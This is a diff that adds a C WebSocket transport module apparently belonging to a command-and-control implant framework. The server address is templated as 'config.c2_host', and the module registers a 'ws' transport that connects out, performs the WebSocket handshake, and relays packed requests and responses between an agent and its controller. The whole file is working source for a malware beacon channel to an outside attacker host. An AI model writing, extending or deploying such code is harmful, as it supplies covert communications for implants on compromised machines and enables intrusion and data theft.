@@ -1,0 +1,204 @@
+#include "transport_ws.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#define WS_HOST "{{ config.c2_host }}"
+#define WS_PORT {{ config.ws_port | default(8765) }}
+#define WS_PATH "/ws"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#pragma comment(lib, "ws2_32.lib")
+
+static int _ws_init_done = 0;
+static void _ws_init(void) {
+    if (!_ws_init_done) {
+        WSADATA wsa;
+        WSAStartup(MAKEWORD(2,2), &wsa);
+        _ws_init_done = 1;
+    }
+}
+#define WS_SOCKET SOCKET
+#define WS_INVALID INVALID_SOCKET
+#define WS_CLOSE(s) closesocket(s)
+#else
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+static void _ws_init(void) {}
+#define WS_SOCKET int
+#define WS_INVALID (-1)
+#define WS_CLOSE(s) close(s)
+#endif
+
+static int _b64_encode(const unsigned char *in, int len, char *out, int out_max) {
+    static const char t[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    int pos = 0;
+    for (int i = 0; i < len && pos < out_max - 4; i += 3) {
+        int n = (in[i] << 16) | ((i+1 < len ? in[i+1] : 0) << 8) | (i+2 < len ? in[i+2] : 0);
+        out[pos++] = t[(n >> 18) & 0x3f];
+        out[pos++] = t[(n >> 12) & 0x3f];
+        out[pos++] = (i+1 < len) ? t[(n >> 6) & 0x3f] : '=';
+        out[pos++] = (i+2 < len) ? t[n & 0x3f] : '=';
+    }
+    out[pos] = '\0';
+    return pos;
+}
+
+static WS_SOCKET _ws_connect(void) {
+    _ws_init();
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(WS_PORT);
+
+    struct hostent *he = gethostbyname(WS_HOST);
+    if (!he) return WS_INVALID;
+    memcpy(&addr.sin_addr, he->h_addr_list[0], he->h_length);
+
+    WS_SOCKET sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock == WS_INVALID) return WS_INVALID;
+
+    if (connect(sock, (struct sockaddr *)&addr, sizeof(addr)) != 0) {
+        WS_CLOSE(sock);
+        return WS_INVALID;
+    }
+
+    /* Minimal WebSocket upgrade handshake */
+    char key[25];
+    unsigned char rnd[16];
+    for (int i = 0; i < 16; i++) rnd[i] = (unsigned char)(rand() & 0xff);
+    _b64_encode(rnd, 16, key, sizeof(key));
+
+    char req[512];
+    int rlen = snprintf(req, sizeof(req),
+        "GET %s HTTP/1.1\r\n"
+        "Host: %s:%d\r\n"
+        "Upgrade: websocket\r\n"
+        "Connection: Upgrade\r\n"
+        "Sec-WebSocket-Key: %s\r\n"
+        "Sec-WebSocket-Version: 13\r\n\r\n",
+        WS_PATH, WS_HOST, WS_PORT, key);
+
+    send(sock, req, rlen, 0);
+
+    char resp[1024];
+    int got = (int)recv(sock, resp, sizeof(resp) - 1, 0);
+    if (got <= 0) { WS_CLOSE(sock); return WS_INVALID; }
+    resp[got] = '\0';
+
+    if (!strstr(resp, "101")) { WS_CLOSE(sock); return WS_INVALID; }
+    return sock;
+}
+
+static int _ws_send_frame(WS_SOCKET sock, const unsigned char *data, int len) {
+    unsigned char hdr[14];
+    int hlen = 0;
+    hdr[0] = 0x82; /* FIN + binary */
+    unsigned char mask_key[4];
+    for (int i = 0; i < 4; i++) mask_key[i] = (unsigned char)(rand() & 0xff);
+
+    if (len < 126) {
+        hdr[1] = 0x80 | (unsigned char)len;
+        hlen = 2;
+    } else if (len < 65536) {
+        hdr[1] = 0x80 | 126;
+        hdr[2] = (unsigned char)(len >> 8);
+        hdr[3] = (unsigned char)(len & 0xff);
+        hlen = 4;
+    } else {
+        hdr[1] = 0x80 | 127;
+        memset(hdr + 2, 0, 4);
+        hdr[6] = (unsigned char)((len >> 24) & 0xff);
+        hdr[7] = (unsigned char)((len >> 16) & 0xff);
+        hdr[8] = (unsigned char)((len >> 8) & 0xff);
+        hdr[9] = (unsigned char)(len & 0xff);
+        hlen = 10;
+    }
+    memcpy(hdr + hlen, mask_key, 4);
+    hlen += 4;
+    send(sock, (const char *)hdr, hlen, 0);
+
+    unsigned char *masked = (unsigned char *)malloc(len);
+    for (int i = 0; i < len; i++) masked[i] = data[i] ^ mask_key[i % 4];
+    int sent = (int)send(sock, (const char *)masked, len, 0);
+    free(masked);
+    return sent;
+}
+
+static char *_ws_recv_frame(WS_SOCKET sock, int *out_len) {
+    unsigned char hdr[2];
+    if (recv(sock, (char *)hdr, 2, 0) != 2) return NULL;
+
+    int payload_len = hdr[1] & 0x7f;
+    int masked = hdr[1] & 0x80;
+
+    if (payload_len == 126) {
+        unsigned char ext[2];
+        recv(sock, (char *)ext, 2, 0);
+        payload_len = (ext[0] << 8) | ext[1];
+    } else if (payload_len == 127) {
+        unsigned char ext[8];
+        recv(sock, (char *)ext, 8, 0);
+        payload_len = (ext[4] << 24) | (ext[5] << 16) | (ext[6] << 8) | ext[7];
+    }
+
+    unsigned char mask_key[4] = {0};
+    if (masked) recv(sock, (char *)mask_key, 4, 0);
+
+    char *buf = (char *)calloc(1, payload_len + 1);
+    int total = 0;
+    while (total < payload_len) {
+        int got = (int)recv(sock, buf + total, payload_len - total, 0);
+        if (got <= 0) { free(buf); return NULL; }
+        total += got;
+    }
+    if (masked) {
+        for (int i = 0; i < payload_len; i++)
+            buf[i] ^= mask_key[i % 4];
+    }
+    if (out_len) *out_len = payload_len;
+    return buf;
+}
+
+static char *ws_request(const char *path, const char *hdrs,
+                         const void *body, int body_len, int *resp_len) {
+    WS_SOCKET sock = _ws_connect();
+    if (sock == WS_INVALID) return NULL;
+
+#ifdef _WIN32
+    DWORD tv = 15000;
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, (const char *)&tv, sizeof(tv));
+#else
+    struct timeval tv = { 15, 0 };
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+#endif
+
+    /* Pack: path\nheaders\nbody */
+    int meta_len = (int)strlen(path) + 1 + (hdrs ? (int)strlen(hdrs) : 0) + 1;
+    int total = meta_len + body_len;
+    unsigned char *pkt = (unsigned char *)calloc(1, total);
+    int pos = 0;
+    memcpy(pkt + pos, path, strlen(path)); pos += (int)strlen(path);
+    pkt[pos++] = '\n';
+    if (hdrs) { memcpy(pkt + pos, hdrs, strlen(hdrs)); pos += (int)strlen(hdrs); }
+    pkt[pos++] = '\n';
+    if (body && body_len > 0) memcpy(pkt + pos, body, body_len);
+
+    _ws_send_frame(sock, pkt, total);
+    free(pkt);
+
+    int rlen = 0;
+    char *resp = _ws_recv_frame(sock, &rlen);
+    WS_CLOSE(sock);
+
+    if (!resp) return NULL;
+    if (resp_len) *resp_len = rlen;
+    return resp;
+}
+
+const transport_t tr_ws = { "ws", ws_request };
